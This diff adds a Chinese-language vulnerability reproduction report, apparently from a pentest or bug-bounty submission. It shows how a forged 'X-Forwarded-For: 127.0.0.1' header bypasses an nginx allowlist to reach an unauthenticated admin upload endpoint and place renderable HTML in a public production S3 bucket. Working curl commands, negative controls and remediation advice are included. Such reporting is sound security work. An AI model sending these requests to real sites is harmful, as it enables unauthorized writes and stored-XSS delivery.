@@ -1,0 +1,92 @@
+# 管理后台 /admin/upload 零鉴权任意文件上传 → 生产静态对象存储桶
+
+## 前置条件
+- 目标后台可达（HTTPS 443），自备标准 User-Agent（裸 curl UA 容易被前置 WAF 先拦）。
+- 无需任何账号 / Cookie / Token / Authorization。
+- 建议直连源站/固定边缘（curl `--noproxy '*'` 或 `--resolve`），避免本地代理改写 X-Forwarded-For。
+- 已知该站静态资源由对象存储桶直接对外（页面 banner、KYC 等图片 URL 指向 `<BUCKET>.s3.<REGION>.amazonaws.com`），可先从前端/接口取一个已有 URL 确认桶名。
+
+## 第 0 步：确认是第一层 nginx 白名单（基线）
+
+```bash
+curl -s -D- -A "$UA" 'https://<HOST>/admin/user/findAll'
+# → HTTP/1.1 403 Forbidden，Content-Length: 548，text/html，<title>403 Forbidden</title>
+```
+
+403 + 548B 是 nginx 自带页，说明访问控制只在前置层。
+
+## 第 1 步：伪造 XFF 首段绕过 + 上传任意扩展名文件
+
+```bash
+printf '%s' '<html><body>MARKER-cat-banner-22821</body></html>' > cb.html
+
+curl -sk -A "$UA" \
+  -H 'X-Forwarded-For: 127.0.0.1' \
+  -F 'file=@cb.html;type=text/html' \
+  -F 'category=banner' \
+  'https://<HOST>/admin/upload'
+# → HTTP/1.1 200 OK
+#   https://<BUCKET>.s3.<REGION>.amazonaws.com/banner/2026111003444243694000017.html
+```
+
+要点：
+- `X-Forwarded-For: 127.0.0.1` 必须放**首段**（`127.0.0.1,8.8.8.8` 也放行；`8.8.8.8,127.0.0.1` 不放行；`127.0.0.10` 不放行 = 精确匹配）。
+- `X-Real-IP: 127.0.0.1` 无效，只认 XFF。
+- 后端不看扩展名、不看 Content-Type，`.html/.svg/.txt/.jpg` 一律接受。
+- `category` 字段决定对象键前缀：`banner` → `banner/`、`common` → `common/`、`user` → `user/`。
+- 对象键 = 服务端「时间戳 + 序号」+ 上传扩展名，**没有 key 参数**；额外字段 `type`/`dir`、filename 中的 `../../` 都不改变键格式 ⇒ 只能新增对象，不能覆盖既有静态资源。
+
+## 第 2 步：匿名回读 + 渲染判据
+
+```bash
+curl -sI 'https://<BUCKET>.s3.<REGION>.amazonaws.com/banner/<key>.html'
+# → HTTP/1.1 200 OK
+#   Content-Type: text/html
+curl -s 'https://<BUCKET>.s3.<REGION>.amazonaws.com/banner/<key>.html'
+# → <html><body>MARKER-cat-banner-22821</body></html>
+```
+
+无头浏览器判据（排除"只是下载"）：
+
+```js
+await page.goto('https://<BUCKET>.s3.<REGION>.amazonaws.com/banner/<key>.html');
+({ url: page.url(),
+   contentType: await page.evaluate(() => document.contentType),
+   text: await page.evaluate(() => document.body.innerText) })
+// → { contentType: "text/html", text: "MARKER-cat-banner-22821" }
+```
+
+## 第 3 步：阴性对照（必做）
+
+```bash
+# 去掉 XFF
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' -A "$UA" \
+  -F 'file=@cb.html;type=text/html' -F 'category=banner' \
+  'https://<HOST>/admin/upload'
+# → 403 548
+
+# 只带 X-Real-IP
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' -A "$UA" \
+  -H 'X-Real-IP: 127.0.0.1' \
+  -F 'file=@cb.html;type=text/html' -F 'category=banner' \
+  'https://<HOST>/admin/upload'
+# → 403 548
+```
+
+两个对照都 403 ⇒ 唯一绕过点是「nginx 信任客户端 XFF」，不是后端本来开放。
+
+## 判据速查
+- 上传 200 且响应里出现 `https://<BUCKET>.s3.<REGION>.amazonaws.com/<prefix>/<ts+seq>.<ext>` = 写入成功。
+- 回读 200 + `Content-Type: text/html` + 正文为我们写入的内容 = HTML 原样渲染，成立。
+- 回读 403 AccessDenied = 仅写入成功、桶不公共读，价值降级。
+- 去掉 XFF 仍 200 = 该站本就没有白名单，直接算后端零鉴权（结论不变，成因不同）。
+
+## 影响与边界
+- 已在线上 banner/KYC 同桶内落对象：桶是生产静态资源桶，写入对象公网可读、HTML 可渲染 → 可作为「可信域/同源静态域」内的存储型 XSS 载体或投递点（需有页面/消息引用该 URL 才能触发）。
+- **不能**覆盖既有静态资源（键由服务端生成、无 key 参数），因此不能直接篡改线上图片/JS。
+- 匿名 S3 直写（PUT 到桶）未验证；不要在没有授权的情况下做任何写/删/ACL 探测。
+
+## 修复要点（供复测对照）
+- nginx 白名单必须基于 TCP 源地址（`allow <真实办公出口 CIDR>; deny all;`），不要用 `$http_x_forwarded_for` 做判据；`real_ip_header` 只对接可信 LB。
+- 后端 `/admin/**`（含 `/admin/upload`）必须做服务端身份校验与角色校验，上传接口再叠加扩展名白名单（按 MIME 真实内容校验）+ 文件名服务端重写 + 落在地面不可执行/不可渲染的存储域。
+- 静态桶开启公共读时设置 `Content-Disposition: attachment` / 独立静态子域，避免 text/html 在同域渲染。
